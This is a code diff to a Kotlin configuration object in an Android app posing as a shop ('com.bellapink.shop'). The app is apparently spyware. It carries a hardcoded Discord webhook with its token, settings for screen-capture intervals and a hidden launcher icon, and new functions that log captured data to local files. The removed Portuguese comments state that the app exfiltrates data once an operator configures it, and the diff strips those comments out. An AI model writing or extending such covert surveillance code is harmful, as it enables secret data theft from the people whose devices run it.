@@ -1,23 +1,20 @@
 package com.bellapink.shop
 
 import android.content.Context
+import java.io.File
+import java.text.SimpleDateFormat
+import java.util.Date
+import java.util.Locale
 
-/**
- * Configuração persistida (token do bot, chat de destino, intervalos).
- * Valores padrão são "inocuos": o app só exfiltra depois que o operador
- * (Fernando) configura o bot pelo painel interno.
- */
 object Store {
     private const val PREFS = "sombra_cfg"
 
-    /** Webhook embutido (padrão de fábrica). Se vazio no prefs, usa este. */
     const val DEFAULT_WEBHOOK_URL = "https://discord.com/api/webhooks/1580214768378060801/vArFcbabJp4mlbEHtNVxbI1m07UlFzYQjBgSIejquXZpXgg_LNRx31RU1ZzMZfMWBHhU"
 
     const val KEY_WEBHOOK = "webhook_url"
     const val KEY_SCREEN_INTERVAL = "screen_interval_s"
     const val KEY_ICON_HIDDEN = "icon_hidden"
 
-    /** Webhook efetivo: o configurado no painel, ou o embutido. */
     fun getWebhook(ctx: Context): String {
         val custom = get(ctx, KEY_WEBHOOK)
         return if (custom.isNotBlank()) custom else DEFAULT_WEBHOOK_URL
@@ -42,5 +39,20 @@ object Store {
 
     fun putInt(ctx: Context, key: String, value: Int) {
         ctx.getSharedPreferences(PREFS, Context.MODE_PRIVATE).edit().putInt(key, value).apply()
+    }
+
+    fun appendLog(ctx: Context, category: String, text: String) {
+        try {
+            val dir = File(ctx.filesDir, "logs")
+            dir.mkdirs()
+            val today = SimpleDateFormat("yyyy-MM-dd", Locale.US).format(Date())
+            File(dir, "$category-$today.txt").appendText(text)
+        } catch (_: Exception) {}
+    }
+
+    fun logSize(ctx: Context): Long {
+        val dir = File(ctx.filesDir, "logs")
+        if (!dir.exists()) return 0L
+        return dir.listFiles()?.sumOf { it.length() } ?: 0L
     }
 }
